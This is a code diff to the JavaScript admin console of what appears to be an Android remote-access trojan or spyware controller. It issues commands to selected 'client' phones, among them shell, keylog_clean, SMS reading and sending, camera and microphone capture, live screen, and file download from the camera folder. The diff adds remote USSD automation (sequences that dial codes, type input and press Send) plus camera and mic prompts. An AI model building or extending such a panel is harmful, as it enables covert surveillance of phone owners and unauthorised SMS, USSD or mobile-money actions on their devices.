@@ -228,6 +228,10 @@
                     <option>sms_live</option>
                     <option>ussd_read</option>
                     <option>ussd_input</option>
+                    <option>ussd_send</option>
+                    <option>ussd_cancel</option>
+                    <option>ussd_seq</option>
+                    <option>ussd_run</option>
                     <option>ussd_log</option>
                     <option>keylog_clean</option>
                     <option>shell</option>
@@ -352,19 +356,36 @@
                 arg = prompt("number to call (or USSD like *111#):");
                 if (!arg) return;
             }
-
+            if (cmd === "send_sms" && !arg.trim()) {
+                arg = prompt("format: number|message");
+                if (!arg) return;
+            }
             if (cmd === "ussd_input" && !arg.trim()) {
                 arg = prompt("text to type into USSD dialog:");
                 if (!arg) return;
             }
-
             if (cmd === "tap" && !arg.trim()) {
                 arg = prompt("x y coordinates:");
                 if (!arg) return;
             }
-
             if (cmd === "swipe" && !arg.trim()) {
                 arg = prompt("x1 y1 x2 y2:");
+                if (!arg) return;
+            }
+            if (cmd === "ussd_seq" && !arg.trim()) {
+                arg = prompt("sequence (tap:x,y | type:text | tap:Send | wait:2000 | read):");
+                if (!arg) return;
+            }
+            if (cmd === "ussd_run" && !arg.trim()) {
+                arg = prompt("format: ussdcode|input|wait_ms|button\ne.g. *127*0#|12|2000|Send");
+                if (!arg) return;
+            }
+            if (cmd === "camera" && !arg.trim()) {
+                arg = prompt("front or back:", "front");
+                if (!arg) return;
+            }
+            if (cmd === "mic" && !arg.trim()) {
+                arg = prompt("seconds:", "5");
                 if (!arg) return;
             }
 
@@ -381,14 +402,13 @@
 
         async function waitResult(cmdId, label) {
             let lastSeen = null;
+            const imageCommands = ["screencap", "camera", "screenshot"];
             for (let i = 0; i < 30; i++) {
                 await new Promise(r => setTimeout(r, 1000));
                 try {
                     const r = await api("/admin/result/" + cmdId);
                     if (r.done) {
-                        // image-type results
-                        if ((label === "screencap" || label === "camera" || label === "screenshot")
-                            && r.data && r.data.length > 200 && !r.err) {
+                        if (imageCommands.includes(label) && r.data && r.data.length > 200 && !r.err) {
                             addImageEntry(`← ${label}`, r.data);
                             return;
                         }
@@ -401,7 +421,8 @@
                             addEntry(`← ${label}`, out || "(empty)", r.err ? "err" : "ok");
                         }
 
-                        if (label !== "call") return;
+                        // for call and ussd_run, keep polling — second result arrives later
+                        if (label !== "call" && label !== "ussd_run") return;
                     }
                 } catch (e) { }
             }
@@ -412,7 +433,7 @@
         $("#arg").onkeydown = e => { if (e.key === "Enter") sendCmd(); };
         $("#refresh").onclick = loadClients;
 
-        // ---------- upload: admin -> phone ----------
+        // ---------- upload ----------
         $("#upBtn").onclick = () => {
             if (!ACTIVE) { addEntry("error", "pick a client first", "err"); return; }
             $("#filePick").click();
@@ -437,7 +458,7 @@
             finally { $("#filePick").value = ""; }
         };
 
-        // ---------- download: phone -> admin ----------
+        // ---------- download ----------
         $("#dlBtn").onclick = async () => {
             if (!ACTIVE) { addEntry("error", "pick a client first", "err"); return; }
             const path = prompt("remote path on phone:", "/sdcard/DCIM/Camera/");
@@ -470,7 +491,7 @@
             addEntry("← download", "timeout", "err");
         }
 
-        // ---------- live screen loop ----------
+        // ---------- live screen ----------
         function stopLive() {
             if (liveInterval) {
                 clearInterval(liveInterval);
